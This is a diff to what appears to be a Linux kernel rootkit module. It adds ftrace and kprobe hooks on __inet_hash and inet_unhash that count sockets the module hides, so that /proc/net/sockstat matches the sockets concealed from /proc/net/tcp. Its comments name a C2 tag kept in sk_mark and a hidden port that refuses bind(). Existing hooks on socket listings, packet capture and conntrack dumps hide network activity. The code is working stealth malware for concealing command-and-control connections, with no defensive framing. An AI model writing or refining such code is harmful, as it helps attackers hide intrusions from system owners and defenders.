@@ -922,6 +922,94 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
     return ret;
 }
 
+/* Live hidden-TCP-socket count for /proc/net/sockstat. sockstat's inuse is
+ * the kernel's live sk_alloc count, so a per-socket delta tracks it exactly,
+ * with no hashinfo walk from a read path (the walk hung 3.10 armed:
+ * unbounded under a socket-table lock held by the reader).
+ *
+ * Countedness lives in this table, NOT in sk_mark: sk_mark is trace.c's C2
+ * tag (set at ESTABLISHED, read by should_hide_sock), and a socket can be
+ * marked after it was hashed, so overloading it would unmark a socket that
+ * hiding still needs and decrement a count that was never incremented.
+ * __inet_hash() is where a TCP sock enters tcp_hashinfo, inet_unhash() where
+ * it leaves; a sock is released only if this table holds it. */
+#define NCH_SK_TRACK_MAX 64
+static struct {
+    spinlock_t lock;
+    int n;
+    struct sock *sk[NCH_SK_TRACK_MAX];
+} nch_sk_track = { .lock = __SPIN_LOCK_UNLOCKED(nch_sk_track.lock) };
+static atomic_t nch_hidden_tcp_socks = ATOMIC_INIT(0);
+notrace int nch_hidden_tcp_sock_count(void)
+{
+    return atomic_read(&nch_hidden_tcp_socks);
+}
+notrace void nch_hidden_tcp_sock_acquire(struct sock *sk)
+{
+    unsigned long flags;
+    int i;
+    spin_lock_irqsave(&nch_sk_track.lock, flags);
+    for (i = 0; i < nch_sk_track.n; i++) {
+        if (nch_sk_track.sk[i] == sk) {
+            spin_unlock_irqrestore(&nch_sk_track.lock, flags);
+            return;
+        }
+    }
+    if (nch_sk_track.n < NCH_SK_TRACK_MAX) {
+        nch_sk_track.sk[nch_sk_track.n++] = sk;
+        atomic_inc(&nch_hidden_tcp_socks);
+    }
+    spin_unlock_irqrestore(&nch_sk_track.lock, flags);
+}
+notrace void nch_hidden_tcp_sock_release(struct sock *sk)
+{
+    unsigned long flags;
+    int i;
+    spin_lock_irqsave(&nch_sk_track.lock, flags);
+    for (i = 0; i < nch_sk_track.n; i++) {
+        if (nch_sk_track.sk[i] == sk) {
+            nch_sk_track.sk[i] = nch_sk_track.sk[--nch_sk_track.n];
+            atomic_dec(&nch_hidden_tcp_socks);
+            break;
+        }
+    }
+    spin_unlock_irqrestore(&nch_sk_track.lock, flags);
+}
+static asmlinkage long (*orig_inet_open_sock)(const struct pt_regs *);
+static asmlinkage long (*orig_inet_close_sock)(const struct pt_regs *);
+static notrace asmlinkage long hooked_inet_open_sock(const struct pt_regs *regs)
+{
+    /* __inet_hash(sk): the socket is on its chain here, so the bound
+     * port/address are final and the hide decision is the same one
+     * /proc/net/tcp makes for its row. */
+    struct sock *sk = (struct sock *)regs->di;
+    long ret = orig_inet_open_sock(regs);
+    if (ret != 0 || !sk)
+        return ret;
+    /* Only live TCP sockets count toward sockstat's TCP inuse. A SYN-recv
+     * request socket and a TIME_WAIT sock also pass through __inet_hash,
+     * but their fields do not match struct sock's inet layout, so
+     * should_hide_sock would misread them (and count a short-lived object
+     * forever if the pair never repeats). */
+    if (sk->sk_family != AF_INET && sk->sk_family != AF_INET6)
+        return ret;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (sk->sk_state == TCP_NEW_SYN_RECV)
+        return ret;
+#endif
+    if (sk->sk_state == TCP_TIME_WAIT)
+        return ret;
+    if (should_hide_sock(sk))
+        nch_hidden_tcp_sock_acquire(sk);
+    return ret;
+}
+static notrace asmlinkage long hooked_inet_close_sock(const struct pt_regs *regs)
+{
+    struct sock *sk = (struct sock *)regs->di;
+    if (sk)
+        nch_hidden_tcp_sock_release(sk);
+    return orig_inet_close_sock(regs);
+}
 /* v6.2x (critic finding): "blocks new binds on hidden port" was claimed
  * but never implemented. Do it for real: deny bind() on the hidden port
  * so the port looks permanently occupied by something invisible. */
@@ -1394,6 +1482,11 @@ static struct ftrace_hook hooks[] = {
     HOOK("tpacket_rcv", hooked_tpacket_rcv, &orig_tpacket_rcv),
     HOOK("ctnetlink_dump_table", hooked_ctnetlink_dump_table,
                                     &orig_ctnetlink_dump_table),
+    /* inet_hashinfo lookup sides: open_sock() is where a TCP socket enters
+     * tcp_hashinfo, close_sock() where it leaves (net/ipv4/inet_hashtables.c).
+     * Optional like the rest: absent symbol = no accounting, never a crash. */
+    HOOK("__inet_hash", hooked_inet_open_sock, &orig_inet_open_sock),
+    HOOK("inet_unhash", hooked_inet_close_sock, &orig_inet_close_sock),
     HOOK("__x64_sys_bind", hooked_inet_bind, &orig_inet_bind),
     HOOK("__ia32_sys_bind", hooked_inet_bind32, &orig_inet_bind32),
     HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
@@ -1789,7 +1882,41 @@ static int ctnetlink_dump_ret(struct kretprobe_instance *ri,
     return 0;
 }
 
+/* Kprobe tier (<4.17): a pre-handler cannot call the original, so the
+ * accounting runs on the entry itself. __inet_hash has already linked the
+ * socket by the time the pre-handler sees it (the hide decision reads only
+ * bound address/port), and inet_unhash releases the same key. Same guards
+ * as the seq_show pre-handler and the ftrace-tier pair. */
+static int hook_inet_hash_kp(struct pt_regs *regs)
+{
+    struct sock *sk = (struct sock *)regs->di;
+
+    if (!sk)
+        return 0;
+    if (sk->sk_family != AF_INET && sk->sk_family != AF_INET6)
+        return 0;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (sk->sk_state == TCP_NEW_SYN_RECV)
+        return 0;
+#endif
+    if (sk->sk_state == TCP_TIME_WAIT)
+        return 0;
+    if (should_hide_sock(sk))
+        nch_hidden_tcp_sock_acquire(sk);
+    return 0;
+}
+static int hook_inet_unhash_kp(struct pt_regs *regs)
+{
+    struct sock *sk = (struct sock *)regs->di;
+
+    if (sk)
+        nch_hidden_tcp_sock_release(sk);
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
+    HOOK("__inet_hash", hook_inet_hash_kp, NULL),
+    HOOK("inet_unhash", hook_inet_unhash_kp, NULL),
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
